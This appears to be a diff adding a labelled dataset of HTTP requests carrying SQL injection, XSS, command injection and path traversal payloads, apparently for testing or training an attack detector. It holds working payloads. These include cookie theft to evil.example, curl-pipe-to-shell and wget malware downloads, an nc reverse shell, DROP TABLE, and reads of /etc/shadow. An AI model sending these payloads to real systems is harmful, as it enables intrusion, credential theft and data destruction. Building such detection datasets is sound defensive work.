@@ -1,0 +1,220 @@
+{"method": "GET", "path": "/api/items", "query": "q=1%27+OR+%271%27%3D%271", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=1%27+OR+%271%27%3D%271", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1%27+OR+1%3D1--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1%27+OR+1%3D1--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=%27+OR+%27a%27%3D%27a", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%27+OR+%27a%27%3D%27a", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=admin%27--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=admin%27--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1+UNION+SELECT+username%2C+password+FROM+users", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1+UNION+SELECT+username%2C+password+FROM+users", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=1+UNION+ALL+SELECT+1%2C2%2C3%2C4--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=1+UNION+ALL+SELECT+1%2C2%2C3%2C4--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=1%3B+DROP+TABLE+users--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=1%3B+DROP+TABLE+users--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1%27+AND+SLEEP%285%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1%27+AND+SLEEP%285%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=1%27+AND+BENCHMARK%281000000%2CMD5%28%27a%27%29%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=1%27+AND+BENCHMARK%281000000%2CMD5%28%27a%27%29%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=1%27+AND+pg_sleep%285%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=1%27+AND+pg_sleep%285%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1%27+UNION+SELECT+table_name+FROM+information_schema.tables--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1%27+UNION+SELECT+table_name+FROM+information_schema.tables--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=1%27+OR+%271%27%3D%271%27+%2F%2A", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=1%27+OR+%271%27%3D%271%27+%2F%2A", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=1%27+AND+extractvalue%281%2Cconcat%280x7e%2Cversion%28%29%29%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=1%27+AND+extractvalue%281%2Cconcat%280x7e%2Cversion%28%29%29%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1%27+WAITFOR+DELAY+%270%3A0%3A5%27--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1%27+WAITFOR+DELAY+%270%3A0%3A5%27--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=1%27+OR+1%3D1%23", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=1%27+OR+1%3D1%23", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=test%27+AND+1%3D0+UNION+SELECT+null%2C+version%28%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=test%27+AND+1%3D0+UNION+SELECT+null%2C+version%28%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1%27+ORDER+BY+10--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1%27+ORDER+BY+10--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=1%27+INTO+OUTFILE+%27%2Ftmp%2Fout.txt%27--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=1%27+INTO+OUTFILE+%27%2Ftmp%2Fout.txt%27--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=1%27OR%271%27%3D%271", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=1%27OR%271%27%3D%271", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1'+OR+'1'%3D'1", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1'+OR+'1'%3D'1", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=1%27%20UNION%20SELECT%201%2C2%2C3--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=1%27%20UNION%20SELECT%201%2C2%2C3--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=1%27%20OR%201%3D1--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=1%27%20OR%201%3D1--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=1%27+AND+updatexml%281%2Cconcat%280x7e%2Cdatabase%28%29%29%2C1%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=1%27+AND+updatexml%281%2Cconcat%280x7e%2Cdatabase%28%29%29%2C1%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "file=1%27+DELETE+FROM+sessions+WHERE+%271%27%3D%271", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "username=1%27+DELETE+FROM+sessions+WHERE+%271%27%3D%271", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "q=1%27+INSERT+INTO+users+VALUES%28%27hacker%27%2C%27pwn%27%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/users/1", "query": "search=1%27+INSERT+INTO+users+VALUES%28%27hacker%27%2C%27pwn%27%29--", "body": "", "attack_type": "sqli"}
+{"method": "GET", "path": "/api/items", "query": "id=%3Cscript%3Ealert%281%29%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3Cscript%3Ealert%281%29%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "file=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "q=%3CSCRIPT%3Efetch%28%27http%3A%2F%2Fevil.example%2F%3Fc%3D%27%2Bdocument.cookie%29%3C%2FSCRIPT%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%3CSCRIPT%3Efetch%28%27http%3A%2F%2Fevil.example%2F%3Fc%3D%27%2Bdocument.cookie%29%3C%2FSCRIPT%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "id=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "file=%3Csvg+onload%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3Csvg+onload%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "q=%3Ciframe+src%3D%27javascript%3Aalert%281%29%27%3E%3C%2Fiframe%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%3Ciframe+src%3D%27javascript%3Aalert%281%29%27%3E%3C%2Fiframe%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "id=javascript%3Aalert%281%29", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=javascript%3Aalert%281%29", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "file=%3Cbody+onload%3Dalert%28%27xss%27%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3Cbody+onload%3Dalert%28%27xss%27%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "q=%3Cdiv+onmouseover%3Dalert%281%29%3Ehover%3C%2Fdiv%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%3Cdiv+onmouseover%3Dalert%281%29%3Ehover%3C%2Fdiv%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "id=%3Cinput+onfocus%3Dalert%281%29+autofocus%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3Cinput+onfocus%3Dalert%281%29+autofocus%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "q=%27%3E%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%27%3E%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "id=%3Cscript%3Ealert(1)%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3Cscript%3Ealert(1)%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "file=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "q=&lt;script&gt;alert(1)&lt;/script&gt;", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "search=&lt;script&gt;alert(1)&lt;/script&gt;", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "id=%3Csvg%2Fonload%3Dalert%28String.fromCharCode%2888%2C83%2C83%29%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3Csvg%2Fonload%3Dalert%28String.fromCharCode%2888%2C83%2C83%29%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "file=%3Ca+href%3Djavascript%3Aalert%281%29%3Eclick%3C%2Fa%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3Ca+href%3Djavascript%3Aalert%281%29%3Eclick%3C%2Fa%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "q=%3Cscript+src%3Dhttp%3A%2F%2Fevil.example%2Fxss.js%3E%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%3Cscript+src%3Dhttp%3A%2F%2Fevil.example%2Fxss.js%3E%3C%2Fscript%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "id=%3Cdetails+open+ontoggle%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3Cdetails+open+ontoggle%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "file=%3Cmarquee+onstart%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3Cmarquee+onstart%3Dalert%281%29%3E", "body": "", "attack_type": "xss"}
+{"method": "GET", "path": "/api/items", "query": "q=%3Bcat+%2Fetc%2Fpasswd", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%3Bcat+%2Fetc%2Fpasswd", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "id=%3B+ls+-la+%2F", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3B+ls+-la+%2F", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "file=%7C+whoami", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%7C+whoami", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "q=%7C%7C+id", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%7C%7C+id", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "id=%26%26+uname+-a", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%26%26+uname+-a", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "file=%3B+curl+http%3A%2F%2Fevil.example%2Fshell.sh+%7C+sh", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3B+curl+http%3A%2F%2Fevil.example%2Fshell.sh+%7C+sh", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "q=%24%28cat+%2Fetc%2Fpasswd%29", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%24%28cat+%2Fetc%2Fpasswd%29", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "id=%60whoami%60", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%60whoami%60", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "file=%3B+python+-c+%27import+os%3B+os.system%28%22id%22%29%27", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3B+python+-c+%27import+os%3B+os.system%28%22id%22%29%27", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "q=%7C+nc+-e+%2Fbin%2Fsh+10.0.0.1+4444", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%7C+nc+-e+%2Fbin%2Fsh+10.0.0.1+4444", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "id=%26%26+cat+%2Fetc%2Fshadow", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%26%26+cat+%2Fetc%2Fshadow", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "file=%3B+wget+http%3A%2F%2Fevil.example%2Fmalware+-O+%2Ftmp%2Fm", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%3B+wget+http%3A%2F%2Fevil.example%2Fmalware+-O+%2Ftmp%2Fm", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "q=%7C+ls+-la", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%7C+ls+-la", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "id=%3B+pwd+%26%26+id", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3B+pwd+%26%26+id", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "file=%60cat+%2Fetc%2Fpasswd%60", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%60cat+%2Fetc%2Fpasswd%60", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "q=%24%28id%29", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%24%28id%29", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "id=%3Bcat+%2Fetc%2Fpasswd", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%3Bcat+%2Fetc%2Fpasswd", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "file=%7C%20whoami", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "username=%7C%20whoami", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "q=%3B+powershell+-Command+Get-Process", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%3B+powershell+-Command+Get-Process", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "id=%26%26+dir+C%3A%5CWindows%5CSystem32", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%26%26+dir+C%3A%5CWindows%5CSystem32", "body": "", "attack_type": "cmdi"}
+{"method": "GET", "path": "/api/items", "query": "file=..%2F..%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "username=..%2F..%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "q=..%2F..%2F..%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "search=..%2F..%2F..%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "id=..%2F..%2F..%2F..%2Fetc%2Fshadow", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=..%2F..%2F..%2F..%2Fetc%2Fshadow", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "file=..%5C..%5CWindows%5Cwin.ini", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "username=..%5C..%5CWindows%5Cwin.ini", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "q=..%5C..%5C..%5Cboot.ini", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "search=..%5C..%5C..%5Cboot.ini", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "id=%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "file=....%2F%2F....%2F%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "username=....%2F%2F....%2F%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "q=%2e%2e%2f%2e%2e%2fetc%2fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%2e%2e%2f%2e%2e%2fetc%2fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "id=..%2F..%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=..%2F..%2Fetc%2Fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "file=..%5c..%5cWindows%5cwin.ini", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "username=..%5c..%5cWindows%5cwin.ini", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "q=%252e%252e%252fetc%252fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "search=%252e%252e%252fetc%252fpasswd", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "id=..%2F..%2F..%2Fvar%2Flog%2Fapache2%2Faccess.log", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=..%2F..%2F..%2Fvar%2Flog%2Fapache2%2Faccess.log", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "file=..%2F..%2Fproc%2Fself%2Fenviron", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "username=..%2F..%2Fproc%2Fself%2Fenviron", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "q=..%2F..%2F..%2F..%2Fetc%2Fhosts", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "search=..%2F..%2F..%2F..%2Fetc%2Fhosts", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/items", "query": "id=..%5C..%5C..%5CUsers%5CAdministrator%5Cdesktop.ini", "body": "", "attack_type": "traversal"}
+{"method": "GET", "path": "/api/users/1", "query": "filter=..%5C..%5C..%5CUsers%5CAdministrator%5Cdesktop.ini", "body": "", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' OR '1'='1\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' OR 1=1--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"' OR 'a'='a\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"admin'--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1 UNION SELECT username, password FROM users\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1 UNION ALL SELECT 1,2,3,4--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1; DROP TABLE users--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' AND SLEEP(5)--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' AND BENCHMARK(1000000,MD5('a'))--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' AND pg_sleep(5)--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' UNION SELECT table_name FROM information_schema.tables--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' OR '1'='1' /*\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' AND extractvalue(1,concat(0x7e,version()))--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' WAITFOR DELAY '0:0:5'--\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"1' OR 1=1#\", \"password\": \"Pass#1234\"}", "attack_type": "sqli"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<script>alert(1)</script>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<script>alert(document.cookie)</script>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<SCRIPT>fetch('http://evil.example/?c='+document.cookie)</SCRIPT>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<img src=x onerror=alert(1)>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<svg onload=alert(1)>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<iframe src='javascript:alert(1)'></iframe>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"javascript:alert(1)\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<body onload=alert('xss')>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<div onmouseover=alert(1)>hover</div>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"<input onfocus=alert(1) autofocus>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"\\\"><script>alert(1)</script>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"'><img src=x onerror=alert(1)>\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"%3Cscript%3Ealert(1)%3C%2Fscript%3E\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"&lt;script&gt;alert(1)&lt;/script&gt;\", \"password\": \"Pass#1234\"}", "attack_type": "xss"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \";cat /etc/passwd\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"; ls -la /\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"| whoami\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"|| id\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"&& uname -a\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"; curl http://evil.example/shell.sh | sh\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"$(cat /etc/passwd)\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"`whoami`\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"; python -c 'import os; os.system(\\\"id\\\")'\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"| nc -e /bin/sh 10.0.0.1 4444\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"&& cat /etc/shadow\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"; wget http://evil.example/malware -O /tmp/m\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"| ls -la\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"; pwd && id\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"`cat /etc/passwd`\", \"password\": \"Pass#1234\"}", "attack_type": "cmdi"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"../../etc/passwd\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
+{"method": "POST", "path": "/api/login", "query": "", "body": "{\"username\": \"../../../etc/passwd\", \"password\": \"Pass#1234\"}", "attack_type": "traversal"}
